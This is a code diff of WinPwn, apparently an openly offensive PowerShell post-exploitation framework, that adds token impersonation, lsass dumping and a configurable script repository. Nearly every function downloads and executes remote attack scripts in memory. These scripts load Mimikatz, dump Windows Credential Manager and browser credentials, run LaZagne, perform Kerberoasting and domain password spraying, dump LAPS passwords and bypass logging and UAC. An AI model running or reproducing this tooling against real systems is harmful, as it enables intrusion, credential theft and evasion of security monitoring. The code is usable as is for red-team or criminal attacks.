@@ -2697,17 +3707,37 @@ function Sharphound
         [Switch]
         $noninteractive,
         [Switch]
-        $consoleoutput   
+        $consoleoutput,
+        [Switch]
+        $alltrustedomains   
     )
-    $Wcl = new-object System.Net.WebClient
-    $Wcl.Proxy.Credentials = [System.Net.CredentialCache]::DefaultNetworkCredentials
+
     
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-Sharphound3.ps1')
+    IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpHound4.ps1')
     Write-Host -ForegroundColor Yellow 'Running Sharphound Collector: '
-    Invoke-Sharphound3
+    
+    if ($noninteractive)
+    {
+        Invoke-Sharphound4 -command "-c All,GPOLocalGroup --OutputDirectory $currentPath"
+    }
+    elseif($alltrustedomains)
+    {
+        IEX($admodule)
+        $TrustedDomains = (Get-ADForest).Domains
+        foreach ($TrustedDomain in $TrustedDomains)
+        {
+            Invoke-Sharphound4 -command "-c All,GPOLocalGroup -d $TrustedDomain --ZipFileName $TrustedDomain.zip --OutputDirectory $currentPath"
+        }
+        
+    }
+    else
+    {
+        $otherdomain = Read-Host -Prompt 'Pleas enter the domain to collect data from: '
+        Invoke-Sharphound4 -command "-c All,GPOLocalGroup -d $otherdomain --OutputDirectory $currentPath"
+    }
 }
 
 function oldchecks
@@ -2716,11 +3746,11 @@ function oldchecks
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
 
     # Sherlock script, P0werUp Scipt, Get-GPP Scripts from p0werspl0it + credential manager dump
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/locksher.ps1')
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/UpPower.ps1')
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/GPpass.ps1')
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/AutoGP.ps1')
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/DumpWCM.ps1')
+    IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/locksher.ps1')
+    IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/UpPower.ps1')
+    IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/GPpass.ps1')
+    IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/AutoGP.ps1')
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/DumpWCM.ps1')
     if(!$consoleoutput){
         Write-Host -ForegroundColor Yellow 'Dumping Windows Credential Manager:'
         Invoke-WCMDump >> $currentPath\Exploitation\WCMCredentials.txt
@@ -2782,7 +3812,7 @@ function itm4nprivesc
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/Invoke-Privesc.ps1')
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/Invoke-Privesc.ps1')
     if(!$consoleoutput)
     {
         Invoke-PrivescCheck -Extended -Report PrivescCheck -Format CSV,HTML,TXT
@@ -2995,7 +4025,7 @@ function otherchecks
         Try {
                 [io.file]::OpenWrite("$path\$outfile").close()
                 Write-Warning "I can write to '$path'"
-	            if(!$consoleoutput){echo $path >> $currentPath\LocalPrivEsc\Writable_PATH_Variable_Folder.txt}else{echo $path}
+              if(!$consoleoutput){echo $path >> $currentPath\LocalPrivEsc\Writable_PATH_Variable_Folder.txt}else{echo $path}
                 $insecure = 1
             }
             Catch {}
@@ -3027,7 +4057,7 @@ function winPEAS
     if (!$noninteractive){invoke-expression 'cmd /c start powershell -Command {$Wcl = new-object System.Net.WebClient;$Wcl.Proxy.Credentials = [System.Net.CredentialCache]::DefaultNetworkCredentials;IEX(New-Object Net.WebClient).DownloadString(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-winPEAS.ps1'');Invoke-winPEAS -command '' '';pause}'}
     if ($noninteractive)
     {
-        IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-winPEAS.ps1')
+        IEX(New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-winPEAS.ps1')
         if(!$consoleoutput){Invoke-winPEAS -command ' ' >> $currentPath\LocalPrivEsc\winPEAS.txt}else{Invoke-winPEAS -command 'cmd'}
     }
     REG DELETE HKCU\Console\ /v VirtualTerminalLevel /f
@@ -3035,13 +4065,13 @@ function winPEAS
 
 function Reg1c1de
 {
-	IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/Invoke-Reg1c1de.ps1')
-	Invoke-Reg1c1de
+  IEX(New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/Invoke-Reg1c1de.ps1')
+  Invoke-Reg1c1de
 }
 
 function Privescmodules
 {
-<#
+  <#
         .DESCRIPTION
         All privesc scripts are executed here.
         Author: @S3cur3Th1sSh1t
@@ -3092,7 +4122,7 @@ __        ___       ____
             Write-Host -ForegroundColor Green '2. winPEAS! '
             Write-Host -ForegroundColor Green '3. Powersploits privesc checks! '
             Write-Host -ForegroundColor Green '4. All other checks! '
-            Write-Host -ForegroundColor Green '5. Exit. '
+            Write-Host -ForegroundColor Green '5. Go back '
             Write-Host "================ WinPwn ================"
             $masterquestion = Read-Host -Prompt 'Please choose wisely, master:'
             
@@ -3105,6 +4135,167 @@ __        ___       ____
             }
         }
         While ($masterquestion -ne 5)  
+
+}
+
+function TokenManipulation
+{
+  <#
+        .DESCRIPTION
+        Token Manipulation / Impersonation.
+        Author: @S3cur3Th1sSh1t
+        License: BSD 3-Clause
+    #>
+    #Post Exploitation
+    [CmdletBinding()]
+    Param (
+        [Switch]
+        $noninteractive,
+        [Switch]
+        $consoleoutput   
+    )
+    if(!$consoleoutput){pathcheck}
+    $currentPath = (Get-Item -Path ".\" -Verbose).FullName
+
+    @'
+             
+__        ___       ____                 
+\ \      / (_)_ __ |  _ \__      ___ __  
+ \ \ /\ / /| | '_ \| |_) \ \ /\ / | '_ \ 
+  \ V  V / | | | | |  __/ \ V  V /| | | |
+   \_/\_/  |_|_| |_|_|     \_/\_/ |_| |_|
+   --> Token Manipulation
+'@
+        if (isadmin)
+        {
+
+
+        do
+        {
+            Write-Host "================ WinPwn ================"
+            Write-Host -ForegroundColor Green '1. List possible users to impersonate and enumerate via Windows API (slow, stealthier)!'
+            Write-Host -ForegroundColor Green '2. List possible users to impersonate via WMI (fast, less stealthy)! '
+            Write-Host -ForegroundColor Green '3. Spawn a new cmd as another user! '
+            Write-Host -ForegroundColor Green '4. Duplicate another users Token and set it for this process! '
+            Write-Host -ForegroundColor Green '5. Same as (3) but use WMI for enumeration (DInvoke enumeration causes some problems on eg WS2012 or older Systems, WMI should still work)! '
+            Write-Host -ForegroundColor Green '6. Same as (4) but use WMI for enumeration! '
+            Write-Host -ForegroundColor Green '7. Spawn a new cmd as another user and impersonate a given Process-ID! '
+            Write-Host -ForegroundColor Green '8. Duplicate a given Process-ID Token and set it for this process! '
+            Write-Host -ForegroundColor Green '9. Go back '
+            Write-Host "================ WinPwn ================"
+            $masterquestion = Read-Host -Prompt 'Please choose wisely, master:'
+            
+            Switch ($masterquestion) 
+            {
+                1{SharpImpersonation -list}
+                2{SharpImpersonation -listwmi}
+                3{SharpImpersonation}
+                4{SharpImpersonation -CurrentThread}
+                5{SharpImpersonation -wmi}
+                6{SharpImpersonation -wmi -CurrentThread}
+                7{$procID = Read-Host -Prompt 'Please enter the target Process ID to impersonate:';SharpImpersonation -procID $procID}
+                8{$procID = Read-Host -Prompt 'Please enter the target Process ID to impersonate:';SharpImpersonation -procID $procID -CurrentThread}
+            }
+        }
+        While ($masterquestion -ne 9)
+        
+        }
+        else
+        {
+             @'
+             
+     __                ___  ___  __     ___  __      __   ___          __               
+\ / /  \ |  |    |\ | |__  |__  |  \     |  /  \    |__) |__      /\  |  \  |\/| | |\ | 
+ |  \__/ \__/    | \| |___ |___ |__/     |  \__/    |__) |___    /~~\ |__/  |  | | | \| 
+                                                                                        
+
+'@   
+
+        }
+
+}
+
+function SharpImpersonation
+{
+[CmdletBinding()]
+    Param (
+        [Switch]
+        $list,
+        [Switch]
+        $listwmi,
+        [Switch]
+        $wmi,
+        [Switch]
+        $CurrentThread,
+        [string]
+        $username = "",
+        [string]
+        $procID = ""
+    )
+
+if (isadmin)
+{
+
+IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpImpersonationNoSpace.ps1')
+
+
+if ($list)
+{
+    Invoke-SharpImpersonation -Command "list"
+    return
+}
+elseif($listwmi)
+{
+    Invoke-SharpImpersonation -Command "list#wmi"
+    return
+}
+
+if ($procID -cne "")
+{
+    if ($CurrentThread)
+    {
+        Invoke-SharpImpersonation -Command "pid:$procID#technique:ImpersonateLoggedOnuser"
+    }
+    else
+    {
+        Invoke-SharpImpersonation -Command "pid:$procID"
+    }
+    return
+}
+
+if($username -eq "")
+{
+    $username = Read-Host -Prompt 'Please enter the username to impersonate:'
+}
+
+$parameters = "user:$username"
+if($wmi)
+{
+    $parameters += "#wmi"
+}
+if ($CurrentThread)
+{
+    $parameters += "#technique:ImpersonateLoggedOnuser"
+}
+Write-Host "Using parameters $parameters"
+Invoke-SharpImpersonation -Command "$parameters"
+
+
+}
+else
+
+{
+
+@'
+             
+     __                ___  ___  __     ___  __      __   ___          __               
+\ / /  \ |  |    |\ | |__  |__  |  \     |  /  \    |__) |__      /\  |  \  |\/| | |\ | 
+ |  \__/ \__/    | \| |___ |___ |__/     |  \__/    |__) |___    /~~\ |__/  |  | | | \| 
+                                                                                        
+
+'@                                                                                        
+
+}
 
 }
 
@@ -3127,13 +4318,19 @@ function laZagnemodule
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
 
-    [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-    Invoke-WebRequest -Uri 'https://github.com/S3cur3Th1sSh1t/Creds/blob/master/exeFiles/wincreds.exe?raw=true' -Outfile $currentPath\WinCreds.exe
+    if ($S3cur3Th1sSh1t_repo -eq "https://raw.githubusercontent.com/S3cur3Th1sSh1t")
+	{
+		Invoke-WebRequest -Uri 'https://github.com/S3cur3Th1sSh1t/Creds/blob/master/exeFiles/wincreds.exe?raw=true' -Outfile $currentPath\WinCreds.exe
+	}
+	else
+	{
+		Invoke-WebRequest -Uri ($S3cur3Th1sSh1t_repo + '/Creds/master/exeFiles/wincreds.exe') -Outfile $currentPath\WinCreds.exe
+	}
     Write-Host -ForegroundColor Yellow 'Checking, if the file was killed by antivirus:'
     if (Test-Path $currentPath\WinCreds.exe)
     {
         Write-Host -ForegroundColor Yellow 'Not killed, Executing:'
-	    if(!$consoleoutput){mkdir $currentPath\Lazagne}
+      if(!$consoleoutput){mkdir $currentPath\Lazagne}
         if(!$consoleoutput){.\WinCreds.exe all >> "$currentPath\Lazagne\Passwords.txt"}else{.\WinCreds.exe all}
         Write-Host -ForegroundColor Yellow 'Results saved to $currentPath\Lazagne\Passwords.txt!'
     }
@@ -3160,8 +4357,8 @@ function latmov
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
 
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/DomainPasswordSpray.ps1')
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/view.ps1')
+    IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/DomainPasswordSpray.ps1')
+    IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/view.ps1')
     $Domain = [System.DirectoryServices.ActiveDirectory.Domain]::GetCurrentDomain().Name
     
     
@@ -3191,26 +4388,39 @@ function Domainpassspray
         $noninteractive,
         [Switch]
         $consoleoutput,
-	[Switch]
+    [Switch]
         $emptypasswords,
-	[Switch]
+    [Switch]
         $usernameaspassword,
         [String]
-        $password   
-    )
+        $password,   
+    [Switch]
+        $pre2k
+)
+    
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/DomainPasswordSpray.ps1')
+    IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/DomainPasswordSpray.ps1')
     $Domain = [System.DirectoryServices.ActiveDirectory.Domain]::GetCurrentDomain().Name
+
+    if($pre2k)
+    {
+        IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/Pre2kSpray.ps1')
+	if(!$consoleoutput){Invoke-Pre2kSpray -Force -outfile $currentPath\Exploitation\Pre2kPasswords.txt}
+	else
+	{
+	  Invoke-Pre2kSpray -Force
+	}
+    }
     
     if ($emptypasswords)
     {
-    	IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/Invoke-SprayEmptyPassword.ps1')
- 	if(!$consoleoutput){Invoke-SprayEmptyPassword -outfile $currentPath\Exploitation\EmptyPasswords.txt}
-	else
-	{
-		Invoke-SprayEmptyPassword
-	}
+      IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/Invoke-SprayEmptyPassword.ps1')
+    if(!$consoleoutput){Invoke-SprayEmptyPassword -outfile $currentPath\Exploitation\EmptyPasswords.txt}
+    else
+    {
+      Invoke-SprayEmptyPassword
+    }
     }
     elseif($usernameaspassword)
     {
@@ -3220,17 +4430,17 @@ function Domainpassspray
     }
     else
     {    	  	
-    	if(!$consoleoutput){Get-DomainUserList -Domain $domain.Name -RemoveDisabled -RemovePotentialLockouts | Out-File -Encoding ascii $currentPath\DomainRecon\userlist.txt}else{$list = Get-DomainUserList -Domain $domain.Name -RemoveDisabled -RemovePotentialLockouts}
-       	if (Test-Path $currentPath\passlist.txt) 
+      if(!$consoleoutput){Get-DomainUserList -Domain $domain.Name -RemoveDisabled -RemovePotentialLockouts | Out-File -Encoding ascii $currentPath\DomainRecon\userlist.txt}else{$list = Get-DomainUserList -Domain $domain.Name -RemoveDisabled -RemovePotentialLockouts}
+        if (Test-Path $currentPath\passlist.txt) 
         {
-        	Invoke-DomainPasswordSpray -UserList $currentPath\DomainRecon\userlist.txt -Domain $domain_Name.Name -PasswordList $currentPath\passlist.txt -OutFile $currentPath\Exploitation\Pwned-creds_Domainpasswordspray.txt
+          Invoke-DomainPasswordSpray -UserList $currentPath\DomainRecon\userlist.txt -Domain $domain_Name.Name -PasswordList $currentPath\passlist.txt -OutFile $currentPath\Exploitation\Pwned-creds_Domainpasswordspray.txt
         }
         else 
         { 
            if(!$consoleoutput){$onepass = Read-Host -Prompt 'Please enter one Password for DomainSpray manually:'}
            if(!$consoleoutput){Invoke-DomainPasswordSpray -UserList $currentPath\DomainRecon\userlist.txt -Domain $domain.Name -Password $onepass -OutFile $currentPath\Exploitation\Pwned-creds_Domainpasswordspray.txt}else{Invoke-DomainPasswordSpray -UserList $list -Domain $domain.Name -Password $password}  
            if(!$consoleoutput){Write-Host "Successfull logins saved to $currentPath\Exploitation\Pwned-creds_Domainpasswordspray.txt"}
-	}
+    }
    }
 }
 
@@ -3246,7 +4456,7 @@ function launcher
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
 
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/wmicmd.ps1')
+    IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/wmicmd.ps1')
     if (Test-Path $currentPath\Exploitation\LocalAdminAccess.txt)
     {
         $exploitHosts = Get-Content "$currentPath\Exploitation\LocalAdminAccess.txt"
@@ -3256,11 +4466,11 @@ function launcher
         $file = "$currentPath\Exploitation\Exploited.txt"
         While($i -ne "quit") 
         {
-	        If ($i -ne $NULL) 
+          If ($i -ne $NULL) 
             {
-		        $i.Trim() | Out-File $file -append
-	        }
-	        $i = Read-Host -Prompt 'Please provide one or more IP-Adress as target:'    
+            $i.Trim() | Out-File $file -append
+          }
+          $i = Read-Host -Prompt 'Please provide one or more IP-Adress as target:'    
         }
 
     }
@@ -3268,10 +4478,10 @@ function launcher
     $stagerfile = "$currentPath\Exploitation\Stager.txt"
     While($Payload -ne "quit") 
     {
-	    If ($Payload -ne $NULL) 
+      If ($Payload -ne $NULL) 
         {
-	        $Payload.Trim() | Out-File $stagerfile -append
-	    }
+          $Payload.Trim() | Out-File $stagerfile -append
+      }
         $Payload = Read-Host -Prompt 'Please provide the code to execute :'
     }
     
@@ -3313,7 +4523,7 @@ function Shareenumeration
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
 
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/view.ps1')
+    IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/view.ps1')
     Write-Host -ForegroundColor Yellow 'Searching for sensitive Files on the Domain-Network, this can take a while:'
     if(!$consoleoutput){Claire >> $currentPath\SensitiveFiles.txt}else{Claire}
     if(!$consoleoutput){shift -qgsNZggitoinaTA >> $currentPath\Networkshares.txt}else{shift -qgsNZggitoinaTA}
@@ -3338,7 +4548,7 @@ function groupsearch
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
 
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/viewdevobfs.ps1')
+    iex ($viewdevobfs)
     $user = Read-Host -Prompt 'Do you want to search for other users than the session-user? (yes/no)'
             if ($user -eq "yes" -or $user -eq "y" -or $user -eq "Yes" -or $user -eq "Y")
             {
@@ -3410,16 +4620,16 @@ function Kerberoasting
     Write-Host -ForegroundColor Red 'Kerberoasting active:'
         
     Write-Host -ForegroundColor Yellow 'Doing Kerberoasting + ASRepRoasting using rubeus. Output goes to .\Exploitation\'
-    iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-Rubeus.ps1')
-    if(!$consoleoutput){Invoke-Rubeus -Command "asreproast /format:hashcat /nowrap" >> $currentPath\Exploitation\ASreproasting.txt}else{Invoke-Rubeus -Command "asreproast /format:hashcat /nowrap"}
-    if(!$consoleoutput){Invoke-Rubeus -Command "kerberoast /format:hashcat /nowrap" >> $currentPath\Exploitation\Kerberoasting_Rubeus.txt}else{Invoke-Rubeus -Command "kerberoast /format:hashcat /nowrap"}
-	Write-Host -ForegroundColor Yellow 'Using the powershell version as backup: '
+    iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-Rubeus.ps1')
+    if(!$consoleoutput){Invoke-Rubeus -Command "asreproast /format:hashcat /nowrap /outfile:$currentPath\Exploitation\ASreproasting.txt"}else{Invoke-Rubeus -Command "asreproast /format:hashcat /nowrap"}
+    if(!$consoleoutput){Invoke-Rubeus -Command "kerberoast /format:hashcat /nowrap /outfile:$currentPath\Exploitation\Kerberoasting_Rubeus.txt"}else{Invoke-Rubeus -Command "kerberoast /format:hashcat /nowrap"}
+  Write-Host -ForegroundColor Yellow 'Using the powershell version as backup: '
 }
 
 function inv-phantom {
     if (isadmin)
     {
-        IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/phantom.ps1')
+        IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/phantom.ps1')
         phantom
     }
     else 
@@ -3431,12 +4641,12 @@ function inv-phantom {
 
 filter ConvertFrom-SDDL
 {
-<#
-.SYNOPSIS
-    Author: Matthew Graeber (@mattifestation)
-.LINK
-    http://www.exploit-monday.com
-#>
+  <#
+      .SYNOPSIS
+      Author: Matthew Graeber (@mattifestation)
+      .LINK
+      http://www.exploit-monday.com
+  #>
 
     Param (
         [Parameter( Position = 0, Mandatory = $True, ValueFromPipeline = $True )]
@@ -3703,11 +4913,11 @@ function Lapschecks
 
     if ($passworddump)
     {
-        IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/viewdevobfs.ps1')
+        IEX ($viewdevobfs)
         if(!$consoleoutput){breviaries -Properties DnsHostName,ms-Mcs-AdmPwd >> "$currentPath\Exploitation\LapsPasswords.txt"}else{Write "-------> Dumping LAPS passwords:";breviaries -Properties DnsHostName,ms-Mcs-AdmPwd}
     }
 
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/SecureThisShit/Creds/master/PowershellScripts/LAPSToolkit.ps1')
+    IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/LAPSToolkit.ps1')
     Write-Host "Checking for LAPS enabled Computers."
     if(!$consoleoutput){Get-LAPSComputers >> "$currentPath\DomainRecon\LapsInformations.txt"}else{Write "-------> LAPS Computers:";Get-LAPSComputers}
     Write-Host "Checking for LAPS Administrator groups."
@@ -3718,20 +4928,19 @@ function Lapschecks
 
 function fruit
 {
-    invoke-expression 'cmd /c start powershell -Command {$Wcl = new-object System.Net.WebClient;$Wcl.Proxy.Credentials = [System.Net.CredentialCache]::DefaultNetworkCredentials;IEX(New-Object Net.WebClient).DownloadString(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/Find-Fruit.ps1'');$network = Read-Host -Prompt ''Please enter the CIDR for the network: (example:192.168.0.0/24)'';Write-Host -ForegroundColor Yellow ''Searching...'';Find-Fruit -FoundOnly -Rhosts $network}'
+   $network = Read-Host -Prompt 'Please enter the CIDR for the network: (example: 192.168.0.0/24)'
+   Write-Host -ForegroundColor Yellow 'Searching...'
+   iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/Find-Fruit.ps1')
+   Find-Fruit -FoundOnly -Rhosts $network
+   pause;    
 }
 
 function Mimiload
 {
-	iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/loadmimi.ps1')
-	mimiload
+  iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/loadmimi.ps1')
+  mimiload
 }
 
-function BlockEtw
-{
-	iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/Invoke-BlockETW.ps1')
-	Invoke-BlockETW
-}
     
 function WinPwn
 {
@@ -3743,7 +4952,9 @@ function WinPwn
     #>
          [CmdletBinding()]
     Param (
-		[alias("help")][Switch]$h,
+    [alias("help")][Switch]$h,
+	[String]
+        $repo,
         [Switch]
         $noninteractive,
         [Switch]
@@ -3781,8 +4992,9 @@ function WinPwn
         [switch]
         $sharpcloud   
     )
-   
-@'
+  scriptblocklogbypass
+  
+  @'
 
              
 __        ___       ____                 
@@ -3795,39 +5007,40 @@ __        ___       ____
 
 '@
 
-	$Help = "
+  $Help = "
 
 
-Usage:
+    Usage:
 
 
 
-WinPwn without any parameters is meant to be used in an interactive shell. There is a guided menu - no need for explanations.
+    WinPwn without any parameters is meant to be used in an interactive shell. There is a guided menu - no need for explanations.
 
-However you can pass several parameters to use it from your favorite C2-Framework. 
+    However you can pass several parameters to use it from your favorite C2-Framework. 
 
-  -noninteractive 	-> No questions for functions so that they run with predefined or user defined parameters  
+    -noninteractive 	-> No questions for functions so that they run with predefined or user defined parameters  
             
-  -consoleoutput    -> The loot/report folders are not created. Every function returns the output to the console so that you can take a look at everything in the Agent logs of your C2-Framework 
+    -consoleoutput    -> The loot/report folders are not created. Every function returns the output to the console so that you can take a look at everything in the Agent logs of your C2-Framework 
+
+    -repo	-> Choose your own offline repo to use all those nice scripts in an environment without internet for example 
+
+    Examples:
 
 
 
-Examples:
+    WinPwn -noninteractive -consoleoutput -DomainRecon 		-> This will return every single domain recon script and function and will probably give you really much output
 
-
-
-WinPwn -noninteractive -consoleoutput -DomainRecon 		-> This will return every single domain recon script and function and will probably give you really much output
-
-WinPwn -noninteractive -consoleoutput -Localrecon 		-> This will enumerate as much information for the local system as possible
+    WinPwn -noninteractive -consoleoutput -Localrecon 		-> This will enumerate as much information for the local system as possible
 														   
-Generalrecon -noninteractive							-> Execute basic local recon functions and store the output in the corresponding folders
+    Generalrecon -noninteractive							-> Execute basic local recon functions and store the output in the corresponding folders
 
-UACBypass -noninteractive -command 'C:\temp\stager.exe' -technique ccmstp	-> Execute a stager in  a high integrity process from a low privileged session
-Kittielocal -noninteractive -consoleoutput -browsercredentials				-> Dump Browser-Credentials via Sharpweb returning the output to console
-Kittielocal -noninteractive -browsercredentials								-> Dump SAM File NTLM-Hashes and store the output in a file
-WinPwn -PowerSharpPack -consoleoutput -noninteractive					    -> Execute Seatbelt, PowerUp, Watson and more C# binaries in memory
-"
-	if($h){return $Help}
+    UACBypass -noninteractive -command 'C:\temp\stager.exe' -technique ccmstp	-> Execute a stager in  a high integrity process from a low privileged session
+    Kittielocal -noninteractive -consoleoutput -browsercredentials				-> Dump Browser-Credentials via Sharpweb returning the output to console
+    Kittielocal -noninteractive -browsercredentials								-> Dump SAM File NTLM-Hashes and store the output in a file
+    WinPwn -PowerSharpPack -consoleoutput -noninteractive					    -> Execute Seatbelt, PowerUp, Watson and more C# binaries in memory
+    WinPwn -repo http://192.168.1.10:8000/WinPwn_Repo	-> Execute WinPwn from a local repo. To create such a repo use the Get_WinPwn_Repo.sh script.
+  "
+  if($h){return $Help}
 	
     if(!$consoleoutput)
     {
@@ -3835,8 +5048,21 @@ WinPwn -PowerSharpPack -consoleoutput -noninteractive					    -> Execute Seatbel
         pathcheck
     }
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
-    AmsiBypass
-    BlockEtw
+    
+	
+	#Added repo parameter by 0x23353435
+	If ($repo)
+    {
+    $Script:S3cur3Th1sSh1t_repo = $repo
+    }
+    else
+    {
+    $Script:S3cur3Th1sSh1t_repo = "https://raw.githubusercontent.com/S3cur3Th1sSh1t"
+    }
+	
+    
+	
+
     if ($noninteractive)
     {
         if ($Domainrecon)
@@ -3911,43 +5137,70 @@ WinPwn -PowerSharpPack -consoleoutput -noninteractive					    -> Execute Seatbel
         Write-Host -ForegroundColor Green '3. Domain recon menu! '
         Write-Host -ForegroundColor Green '4. Local privilege escalation check menu! '
         Write-Host -ForegroundColor Green '5. Get SYSTEM using Windows vulnerabilities! '
-	    Write-Host -ForegroundColor Green '6. Bypass UAC! '
-	    Write-Host -ForegroundColor Green '7. Get a SYSTEM Shell! '
+	Write-Host -ForegroundColor Green '6. Bypass UAC! '
+	Write-Host -ForegroundColor Green '7. Get a SYSTEM Shell! '
         Write-Host -ForegroundColor Green '8. Kerberoasting! '
         Write-Host -ForegroundColor Green '9. Loot local Credentials! '
         Write-Host -ForegroundColor Green '10. Create an ADIDNS node or remove it! '
         Write-Host -ForegroundColor Green '11. Sessiongopher! '
         Write-Host -ForegroundColor Green '12. Kill the event log services for stealth! '
-	    Write-Host -ForegroundColor Green '13. PowerSharpPack menu!'
-	    Write-Host -ForegroundColor Green '14. Load custom C# Binaries from a webserver to Memory and execute them!'
-	    Write-Host -ForegroundColor Green '15. DomainPasswordSpray Attacks!'
-	    Write-Host -ForegroundColor Green '16. Reflectively load Mimik@tz into memory!'
-        Write-Host -ForegroundColor Green '17. Exit. '
+	Write-Host -ForegroundColor Green '13. PowerSharpPack menu!'
+	Write-Host -ForegroundColor Green '14. Load custom C# Binaries from a webserver to Memory and execute them!'
+	Write-Host -ForegroundColor Green '15. DomainPasswordSpray Attacks!'
+	Write-Host -ForegroundColor Green '16. Reflectively load Mimik@tz into memory!'
+	Write-Host -ForegroundColor Green '17. Dump lsass via various techniques!'
+    Write-Host -ForegroundColor Green '18. Impersonate other Users on this system via Token Manipulation!'
+    Write-Host -ForegroundColor Green '19. Execute custom Rubeus commands!'
+        Write-Host -ForegroundColor Green '20. Exit. '
         Write-Host "================ WinPwn ================"
